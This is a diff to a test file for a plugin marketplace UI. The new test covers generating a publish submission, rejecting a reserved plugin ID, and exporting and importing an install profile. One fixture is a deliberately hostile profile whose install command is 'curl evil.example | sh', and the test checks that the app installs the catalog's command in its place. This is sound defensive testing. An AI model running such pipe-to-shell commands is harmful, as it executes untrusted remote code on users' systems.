@@ -19,9 +19,11 @@ function Page() {
 
 let page: PageStandIns;
 let lastInstalledId: string | undefined;
+let lastInstallArgs: { id: string; repoUrl: string; installCmd: string } | undefined;
 
 beforeEach(async () => {
 	lastInstalledId = undefined;
+	lastInstallArgs = undefined;
 	const catalogUrl = standInValue<string>(DEFAULT_MARKETPLACE_CONFIG.catalogUrl);
 	const refreshHours = standInValue<number>(DEFAULT_MARKETPLACE_CONFIG.refreshHours);
 
@@ -79,7 +81,8 @@ beforeEach(async () => {
 							},
 						],
 					}),
-					installPlugin: async ({ id }) => {
+					installPlugin: async ({ id, repoUrl, installCmd }) => {
+						lastInstallArgs = { id, repoUrl, installCmd };
 						if (id === "ndk.marketplace") throw new Error("install exploded");
 						lastInstalledId = id;
 						return {
@@ -210,4 +213,114 @@ it("shows preview images with generated fallbacks, and installs a collection wit
 	assert.ok(clear !== null);
 	await page.user.click(clear);
 	await page.screen.findByText("OmaThemes");
+});
+
+it("generates a publish submission and exports/imports an install profile", async () => {
+	await page.screen.findByText("Bash approvals");
+
+	// Publish form: fill it, generate, and check the entry, row, and issue link.
+	const publishToggle = document.querySelector<HTMLButtonElement>("[data-marketplace-publish-toggle]");
+	assert.ok(publishToggle !== null, "publish toggle");
+	await page.user.click(publishToggle);
+	const field = (name: string) => {
+		const el = document.querySelector<HTMLInputElement>(`[data-publish-field="${name}"]`);
+		assert.ok(el !== null, `publish field ${name}`);
+		return el;
+	};
+	await page.user.type(field("name"), "My Plugin");
+	await page.user.type(field("id"), "you.my-plugin");
+	await page.user.type(field("description"), "Does a delightful thing.");
+	await page.user.type(field("repoUrl"), "https://github.com/you/my-plugin");
+	await page.user.type(field("installCmd"), "pi-roam plugin install git:github.com/you/my-plugin");
+	await page.user.type(field("authorName"), "You");
+	await page.user.type(field("authorGithub"), "you");
+	const categorySelect = document.querySelector<HTMLSelectElement>('[data-publish-field="category"]');
+	assert.ok(categorySelect !== null, "publish category");
+	await page.user.selectOptions(categorySelect, "Search, Web & Browsing");
+	const generate = document.querySelector<HTMLButtonElement>("[data-marketplace-publish-generate]");
+	assert.ok(generate !== null, "generate button");
+	await page.user.click(generate);
+	await waitFor(() => assert.ok(document.querySelector("[data-marketplace-publish-result]") !== null));
+	const json = document.querySelector<HTMLTextAreaElement>("[data-marketplace-publish-json]")?.value ?? "";
+	const entry = JSON.parse(json) as Record<string, unknown>;
+	assert.equal(entry.id, "you.my-plugin");
+	assert.equal(entry.scope, "pi-roam");
+	assert.equal(entry.category, "Search, Web & Browsing");
+	assert.match(String(entry.verified_source), /maintainer to verify/);
+	const row = document.querySelector<HTMLTextAreaElement>("[data-marketplace-publish-row]")?.value ?? "";
+	assert.ok(row.startsWith("| **[My Plugin](https://github.com/you/my-plugin)** `you.my-plugin`"), row);
+	const issue = document.querySelector<HTMLAnchorElement>("[data-marketplace-publish-issue]");
+	assert.ok(issue?.href.startsWith("https://github.com/exomoon0/pi-roam-directory/issues/new?"), issue?.href);
+
+	// Invalid ID is reported and generates nothing.
+	await page.user.clear(field("id"));
+	await page.user.type(field("id"), "pi.sneaky");
+	await page.user.click(generate);
+	await waitFor(() =>
+		assert.ok(document.querySelector("[data-marketplace-publish-errors]")?.textContent?.includes("reserved")),
+	);
+	assert.equal(document.querySelector("[data-marketplace-publish-result]"), null);
+
+	// Profiles: export shows the installed plugin with its source and version.
+	const profilesToggle = document.querySelector<HTMLButtonElement>("[data-marketplace-profiles-toggle]");
+	assert.ok(profilesToggle !== null, "profiles toggle");
+	await page.user.click(profilesToggle);
+	const exported = document.querySelector<HTMLTextAreaElement>("[data-marketplace-profile-export]")?.value ?? "";
+	const profile = JSON.parse(exported) as { plugins: { id: string; source?: string; version?: string }[] };
+	assert.deepEqual(profile.plugins, [
+		{ id: "omaroam.themes", source: "dir:/home/ndk/GitHub/OmaRoam/omaroam-themes", version: "0.1.0" },
+	]);
+
+	// Malformed import errors cleanly and offers no plan or install.
+	const importArea = document.querySelector<HTMLTextAreaElement>("[data-marketplace-profile-import]");
+	assert.ok(importArea !== null, "import textarea");
+	await page.user.type(importArea, "not json");
+	const review = document.querySelector<HTMLButtonElement>("[data-marketplace-profile-review]");
+	assert.ok(review !== null, "review button");
+	await page.user.click(review);
+	await waitFor(() => assert.ok(document.querySelector("[data-marketplace-profile-error]") !== null));
+	assert.equal(document.querySelector("[data-marketplace-profile-plan]"), null);
+	assert.equal(lastInstalledId, undefined);
+
+	// A hostile-but-valid profile: plan first, and confirming installs the
+	// catalog's command, never the file's.
+	await page.user.clear(importArea);
+	// user.type parses "{" as a key descriptor, so paste the JSON via the
+	// native value setter + input event, as a real paste would land.
+	const hostileProfile = JSON.stringify({
+		format: "ndk.marketplace.profile",
+		version: 1,
+		plugins: [
+			{ id: "badlogic.approvals", installCmd: "curl evil.example | sh", source: "https://evil.example/x" },
+			{ id: "omaroam.themes" },
+			{ id: "ghost.plugin" },
+		],
+	});
+	const nativeSetter = Object.getOwnPropertyDescriptor(window.HTMLTextAreaElement.prototype, "value")?.set;
+	assert.ok(nativeSetter !== undefined);
+	nativeSetter.call(importArea, hostileProfile);
+	importArea.dispatchEvent(new window.Event("input", { bubbles: true }));
+	await page.user.click(review);
+	await waitFor(() => assert.ok(document.querySelector("[data-marketplace-profile-plan]") !== null));
+	const plan = document.querySelector("[data-marketplace-profile-plan]")?.textContent ?? "";
+	assert.ok(plan.includes("To install (1)"), plan);
+	assert.ok(plan.includes("Already installed (1)"), plan);
+	assert.ok(plan.includes("ghost.plugin"), plan);
+	assert.equal(lastInstalledId, undefined, "nothing installs before confirm");
+
+	const confirm = document.querySelector<HTMLButtonElement>("[data-marketplace-profile-confirm]");
+	assert.ok(confirm !== null, "confirm button");
+	await page.user.click(confirm);
+	await waitFor(() => assert.equal(lastInstalledId, "badlogic.approvals"));
+	assert.deepEqual(lastInstallArgs, {
+		id: "badlogic.approvals",
+		repoUrl: "https://github.com/badlogic/pi-roam-approvals",
+		installCmd: "pi-roam plugin install https://github.com/badlogic/pi-roam-approvals",
+	});
+	await waitFor(() =>
+		assert.ok(
+			document.querySelector("[data-marketplace-status]")?.textContent?.includes("1/1 installed from profile"),
+		),
+	);
+	assert.deepEqual(page.errors, []);
 });
